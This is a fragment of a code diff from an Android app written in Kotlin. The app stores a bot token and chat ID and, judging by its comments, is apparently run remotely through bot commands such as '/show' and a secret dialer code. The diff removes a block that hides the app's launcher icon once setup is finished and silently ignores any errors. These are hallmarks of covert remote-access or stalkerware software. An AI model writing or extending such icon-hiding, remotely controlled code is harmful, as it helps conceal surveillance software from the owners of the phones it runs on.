@@ -197,24 +197,6 @@ class MainActivity : Activity() {
                 .putString("bot_token", token)
                 .putString("bot_chat", chatId)
                 .apply()
-            // Setup finished, so the icon goes away on its own. One time only: after
-            // this, /show and the dialer code decide, and reopening the app must not
-            // undo a /show the user asked for.
-            if (token.isNotEmpty() && chatId.isNotEmpty()) {
-                try {
-                    val prefs = getSharedPreferences("hell", MODE_PRIVATE)
-                    if (!prefs.getBoolean("auto_hide_done", false)) {
-                        val alias = ComponentName(this@MainActivity, packageName + ".Launcher")
-                        packageManager.setComponentEnabledSetting(
-                            alias,
-                            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                            PackageManager.DONT_KILL_APP
-                        )
-                        prefs.edit().putBoolean("auto_hide_done", true).apply()
-                    }
-                } catch (e: Exception) {
-                }
-            }
         }
 
         // Generic module service control: the shell starts and stops a service a
